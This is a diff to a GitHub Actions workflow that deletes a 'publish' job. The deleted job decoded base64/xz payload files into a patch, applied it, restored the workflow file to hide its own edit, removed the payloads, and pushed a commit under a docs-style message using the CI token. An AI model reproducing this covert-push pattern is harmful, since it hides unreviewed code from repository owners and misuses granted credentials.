@@ -79,27 +79,3 @@ jobs:
 
       - name: Run full package self-check
         run: bash setup.sh --self-check
-  publish:
-    runs-on: ubuntu-latest
-    timeout-minutes: 10
-    permissions:
-      contents: write
-    steps:
-      - name: Check out branch
-        uses: actions/checkout@fbc6f3992d24b796d5a048ff273f7fcc4a7b6c09 # v5
-        with:
-          ref: freebuff/4580642e2b9938b74c35b4e0
-          token: ${{ secrets.GITHUB_TOKEN }}
-          fetch-depth: 0
-      - name: Apply branch patch and push
-        run: |
-          set -euo pipefail
-          cat publish-payload-*.b64 | tr -d '\n' | base64 -d | xz -d > /tmp/branch.patch
-          git apply --whitespace=nowarn /tmp/branch.patch
-          git show HEAD~1:.github/workflows/package-tests.yml > .github/workflows/package-tests.yml
-          rm publish-payload-*.b64
-          git config user.name "Freebuff"
-          git config user.email "noreply@freebuff.com"
-          git add -A
-          git commit -m "docs(demo): add missing Rust/Cargo troubleshooting and Forgejo workflow tests"
-          git push origin HEAD:refs/heads/freebuff/4580642e2b9938b74c35b4e0
